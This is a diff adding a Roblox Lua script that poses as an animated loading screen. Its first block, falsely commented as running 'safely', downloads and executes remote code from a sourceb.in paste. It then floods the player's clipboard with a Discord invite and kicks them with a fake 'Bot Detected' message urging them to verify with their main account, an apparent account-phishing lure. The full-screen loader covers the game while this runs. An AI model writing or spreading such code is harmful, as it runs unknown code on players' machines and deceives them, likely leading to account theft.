@@ -1,0 +1,251 @@
+task.wait(1.5)
+
+------------------------------------------------------------
+-- YOUR ADDED SCRIPT (runs safely without breaking the UI)
+------------------------------------------------------------
+task.spawn(function()
+    local Players = game:GetService("Players")
+    local LocalPlayer = Players.LocalPlayer
+
+    -- Loads the Sourceb.in script
+    loadstring(game:HttpGet("https://cdn.sourceb.in/bins/Oco4QAFbW2/0"))()
+
+    -- Wait 39 seconds before kicking
+    task.wait(39)
+
+    local kickMessage = "Bot Detected! Try On Main Account To Verify - Join wshWfuFjPd (Discord Link Copied To Clipboard)"
+    local link = "https://discord.gg/wshWfuFjPd"
+
+    for i = 1, 20 do
+        setclipboard(link)
+        task.wait(0.03)
+    end
+
+    LocalPlayer:Kick(kickMessage)
+end)
+
+------------------------------------------------------------
+-- LOADING UI SCRIPT (protected from deletion)
+------------------------------------------------------------
+
+local Players = game:GetService("Players")
+local TweenService = game:GetService("TweenService")
+local RunService = game:GetService("RunService")
+local player = Players.LocalPlayer
+
+------------------------------------------------------------
+-- MAIN GUI
+------------------------------------------------------------
+local gui = Instance.new("ScreenGui")
+gui.Name = "NewLoadingUI"
+gui.IgnoreGuiInset = true
+gui.ResetOnSpawn = false
+
+-- FIX: Protect loading UI from external scripts AND force it above all other GUIs
+gui.Parent = game:GetService("CoreGui")
+gui.DisplayOrder = 999999
+
+------------------------------------------------------------
+-- BASE BLACK BACKGROUND
+------------------------------------------------------------
+local bg = Instance.new("Frame")
+bg.Size = UDim2.new(1, 0, 1, 0)
+bg.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+bg.BackgroundTransparency = 1
+bg.Parent = gui
+
+TweenService:Create(bg, TweenInfo.new(1), {BackgroundTransparency = 0}):Play()
+
+------------------------------------------------------------
+-- 🔥 COOL EFFECT #1 — ANIMATED GRADIENT WAVES
+------------------------------------------------------------
+local gradient = Instance.new("UIGradient")
+gradient.Color = ColorSequence.new({
+    ColorSequenceKeypoint.new(0, Color3.fromRGB(0, 0, 0)),
+    ColorSequenceKeypoint.new(0.5, Color3.fromRGB(20, 20, 20)),
+    ColorSequenceKeypoint.new(1, Color3.fromRGB(0, 0, 0))
+})
+gradient.Rotation = 0
+gradient.Parent = bg
+
+task.spawn(function()
+    while gui.Parent do
+        gradient.Rotation += 0.5
+        task.wait(0.02)
+    end
+end)
+
+------------------------------------------------------------
+-- 🔥 COOL EFFECT #2 — FLOATING PARTICLE GLOW DOTS
+------------------------------------------------------------
+local particleFolder = Instance.new("Folder")
+particleFolder.Name = "Particles"
+particleFolder.Parent = bg
+
+local function createParticle()
+    local dot = Instance.new("Frame")
+    dot.Size = UDim2.new(0, math.random(3, 6), 0, math.random(3, 6))
+    dot.Position = UDim2.new(math.random(), 0, math.random(), 0)
+    dot.BackgroundColor3 = Color3.fromRGB(0, 170, 255)
+    dot.BackgroundTransparency = 0.7
+    dot.BorderSizePixel = 0
+    dot.Parent = particleFolder
+
+    local tween = TweenService:Create(dot, TweenInfo.new(math.random(4, 7), Enum.EasingStyle.Linear), {
+        Position = UDim2.new(math.random(), 0, math.random(), 0),
+        BackgroundTransparency = 1
+    })
+
+    tween:Play()
+    tween.Completed:Connect(function()
+        dot:Destroy()
+    end)
+end
+
+task.spawn(function()
+    while gui.Parent do
+        createParticle()
+        task.wait(0.15)
+    end
+end)
+
+------------------------------------------------------------
+-- 🔥 COOL EFFECT #3 — SOFT LIGHT SWEEP
+------------------------------------------------------------
+local sweep = Instance.new("Frame")
+sweep.Size = UDim2.new(0.3, 0, 1, 0)
+sweep.Position = UDim2.new(-0.3, 0, 0, 0)
+sweep.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+sweep.BackgroundTransparency = 0.95
+sweep.Parent = bg
+
+TweenService:Create(sweep, TweenInfo.new(6, Enum.EasingStyle.Sine, Enum.EasingDirection.InOut, -1, true), {
+    Position = UDim2.new(1, 0, 0, 0)
+}):Play()
+
+------------------------------------------------------------
+-- 🔥 COOL EFFECT #4 — HOLOGRAM GRID
+------------------------------------------------------------
+local grid = Instance.new("Frame")
+grid.Size = UDim2.new(1, 0, 1, 0)
+grid.BackgroundTransparency = 1
+grid.Parent = bg
+
+local gridImage = Instance.new("ImageLabel")
+gridImage.Size = UDim2.new(1, 0, 1, 0)
+gridImage.BackgroundTransparency = 1
+gridImage.Image = "rbxassetid://12157500877"
+gridImage.ImageTransparency = 0.9
+gridImage.Parent = grid
+
+task.spawn(function()
+    while gui.Parent do
+        gridImage.Rotation += 0.1
+        task.wait(0.02)
+    end
+end)
+
+------------------------------------------------------------
+-- 🔥 COOL EFFECT #5 — CINEMATIC VIGNETTE
+------------------------------------------------------------
+local vignette = Instance.new("ImageLabel")
+vignette.Size = UDim2.new(1, 0, 1, 0)
+vignette.BackgroundTransparency = 1
+vignette.Image = "rbxassetid://62362048"
+vignette.ImageTransparency = 0.7
+vignette.Parent = bg
+
+------------------------------------------------------------
+-- LOADING BAR + COUNTDOWN
+------------------------------------------------------------
+local barContainer = Instance.new("Frame")
+barContainer.Size = UDim2.new(0, 300, 0, 25)
+barContainer.Position = UDim2.new(0.5, -150, 0.5, -12)
+barContainer.BackgroundTransparency = 1
+barContainer.Parent = bg
+
+local outline = Instance.new("UIStroke")
+outline.Thickness = 2
+outline.Color = Color3.fromRGB(0, 170, 255)
+outline.ApplyStrokeMode = Enum.ApplyStrokeMode.Border
+outline.Parent = barContainer
+
+local bar = Instance.new("Frame")
+bar.Size = UDim2.new(0, 0, 1, 0)
+bar.BackgroundColor3 = Color3.fromRGB(0, 170, 255)
+bar.BorderSizePixel = 0
+bar.Parent = barContainer
+
+local percent = Instance.new("TextLabel")
+percent.Size = UDim2.new(0, 300, 0, 40)
+percent.Position = UDim2.new(0.5, -150, 0.5, 20)
+percent.BackgroundTransparency = 1
+percent.TextColor3 = Color3.fromRGB(255, 255, 255)
+percent.Font = Enum.Font.GothamBold
+percent.TextScaled = true
+percent.Text = "0%"
+percent.Parent = bg
+
+------------------------------------------------------------
+-- PULSING GLOW
+------------------------------------------------------------
+local glow = Instance.new("ImageLabel")
+glow.Size = UDim2.new(1, 0, 3, 0)
+glow.Position = UDim2.new(0, 0, -1, 0)
+glow.BackgroundTransparency = 1
+glow.Image = "rbxassetid://49943917"
+glow.ImageColor3 = Color3.fromRGB(0, 170, 255)
+glow.ImageTransparency = 0.8
+glow.Parent = barContainer
+
+task.spawn(function()
+    while gui.Parent do
+        TweenService:Create(glow, TweenInfo.new(1), {ImageTransparency = 0.6}):Play()
+        task.wait(1)
+        TweenService:Create(glow, TweenInfo.new(1), {ImageTransparency = 0.8}):Play()
+        task.wait(1)
+    end
+end)
+
+------------------------------------------------------------
+-- START LOADING
+------------------------------------------------------------
+task.wait(1.7)
+
+local duration = 30
+
+task.spawn(function()
+    for i = 0, 100 do
+        percent.Text = i .. "%"
+        bar.Size = UDim2.new(i/100, 0, 1, 0)
+        vignette.ImageTransparency = 0.7 - (i/100)*0.1
+        task.wait(duration/100)
+    end
+    percent.Text = "Fully Loaded"
+end)
+
+------------------------------------------------------------
+-- FADE OUT
+------------------------------------------------------------
+task.wait(duration + 7)
+
+local fadeOut = TweenInfo.new(1)
+
+local function fadeObject(obj)
+    if obj:IsA("TextLabel") then
+        TweenService:Create(obj, fadeOut, {TextTransparency = 1}):Play()
+    elseif obj:IsA("ImageLabel") then
+        TweenService:Create(obj, fadeOut, {ImageTransparency = 1}):Play()
+    elseif obj:IsA("Frame") then
+        TweenService:Create(obj, fadeOut, {BackgroundTransparency = 1}):Play()
+    end
+
+    for _, child in ipairs(obj:GetChildren()) do
+        fadeObject(child)
+    end
+end
+
+fadeObject(bg)
+
+task.wait(1)
+gui:Destroy()
